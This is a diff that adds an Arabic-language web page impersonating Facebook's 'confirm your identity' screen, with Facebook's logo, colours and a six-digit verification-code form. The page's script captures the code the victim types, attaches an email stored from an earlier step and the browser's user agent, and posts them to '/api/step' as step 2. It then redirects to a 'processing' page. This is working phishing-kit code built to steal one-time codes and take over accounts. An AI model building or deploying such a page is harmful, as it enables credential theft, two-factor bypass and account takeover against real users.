@@ -1,0 +1,104 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1,viewport-fit=cover">
+<title>تأكيد الهوية</title>
+<meta name="theme-color" content="#ffffff">
+<link rel="icon" href="data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 100 100'><circle cx='50' cy='50' r='50' fill='%231877f2'/><text x='50' y='74' font-size='76' font-weight='900' font-family='Helvetica,Arial' text-anchor='middle' fill='white'>f</text></svg>">
+<style>
+*{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+html,body{margin:0;padding:0;min-height:100%;background:#fff;color:#1c1e21;font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;-webkit-font-smoothing:antialiased}
+.bar{display:flex;align-items:center;justify-content:space-between;padding:12px 16px;background:#fff;border-bottom:1px solid #e4e6eb;position:sticky;top:0;z-index:10}
+.back{width:36px;height:36px;border-radius:50%;background:#e4e6eb;display:flex;align-items:center;justify-content:center;cursor:pointer;border:0}
+.back svg{width:20px;height:20px;stroke:#1c1e21;fill:none;stroke-width:2.4;stroke-linecap:round;stroke-linejoin:round}
+.brand{font-size:22px;font-weight:900;color:#1877f2;letter-spacing:-1px;font-family:Helvetica,Arial,sans-serif}
+.spacer{width:36px}
+.page{max-width:480px;margin:0 auto;padding:28px 24px 48px}
+h1{font-size:24px;font-weight:700;margin:0 0 12px;color:#1c1e21;line-height:1.25}
+p{font-size:15px;color:#1c1e21;line-height:1.5;margin:0 0 24px}
+.code-row{display:flex;justify-content:center;gap:8px;direction:ltr;margin:0 0 20px}
+.code-row input{width:44px;height:52px;font-size:22px;font-weight:600;text-align:center;border:1px solid #ccd0d5;border-radius:8px;color:#1c1e21;background:#fff;outline:none;font-family:inherit;padding:0}
+.code-row input:focus{border-color:#1877f2;box-shadow:0 0 0 1px #1877f2}
+.code-row input:not(:placeholder-shown){border-color:#1877f2}
+button.submit{width:100%;padding:12px;font-size:15px;font-weight:600;border:0;border-radius:6px;background:#1877f2;color:#fff;cursor:pointer;font-family:inherit;margin-top:4px}
+button.submit:disabled{background:#e4e6eb;color:#bcc0c4}
+a.alt{display:block;text-align:center;color:#1877f2;font-size:15px;text-decoration:none;margin-top:20px;font-weight:500}
+a.alt:hover{text-decoration:underline}
+</style>
+</head>
+<body>
+
+<div class="bar">
+  <button class="back" onclick="history.back()" aria-label="رجوع">
+    <svg viewBox="0 0 24 24"><polyline points="15 18 9 12 15 6"/></svg>
+  </button>
+  <div class="brand">facebook</div>
+  <div class="spacer"></div>
+</div>
+
+<div class="page">
+  <h1>تأكيد هويتك</h1>
+  <p>سوف نرسل لك رمزًا إلى رقم هاتفك. أدخل الرمز المكون من 6 أرقام بعد استلامه.</p>
+
+  <form id="f">
+    <div class="code-row" id="row">
+      <input maxlength="1" inputmode="numeric" autocomplete="one-time-code" autofocus>
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+      <input maxlength="1" inputmode="numeric">
+    </div>
+    <button type="submit" class="submit" id="b" disabled>متابعة</button>
+  </form>
+
+  <a class="alt" href="#">جرب طريقة أخرى</a>
+</div>
+
+<script>
+const inputs = [...document.querySelectorAll('#row input')];
+const btn = document.getElementById('b');
+
+inputs.forEach((el, i) => {
+  el.addEventListener('input', () => {
+    el.value = el.value.replace(/\D/g, '');
+    if (el.value && i < inputs.length - 1) inputs[i + 1].focus();
+    btn.disabled = inputs.some(x => !x.value);
+    if (inputs.every(x => x.value)) submit();
+  });
+  el.addEventListener('keydown', (e) => {
+    if (e.key === 'Backspace' && !el.value && i > 0) inputs[i - 1].focus();
+  });
+  el.addEventListener('paste', (e) => {
+    const t = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '');
+    if (t.length) {
+      e.preventDefault();
+      inputs.forEach((x, k) => x.value = t[k] || '');
+      btn.disabled = inputs.some(x => !x.value);
+      if (inputs.every(x => x.value)) submit();
+    }
+  });
+});
+
+async function submit() {
+  const code = inputs.map(x => x.value).join('');
+  btn.disabled = true; btn.textContent = 'جاري التحقق…';
+  try {
+    await fetch('/api/step', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        step: 2,
+        code,
+        email: sessionStorage.getItem('email') || '',
+        ua: navigator.userAgent
+      })
+    });
+  } catch(e) {}
+  setTimeout(() => { location.href = '/processing.html'; }, 500);
+}
+
+document.getElementById('f').addEventListener('submit', (e) => { e.preventDefault(); submit(); });
+</script>
+</body></html>
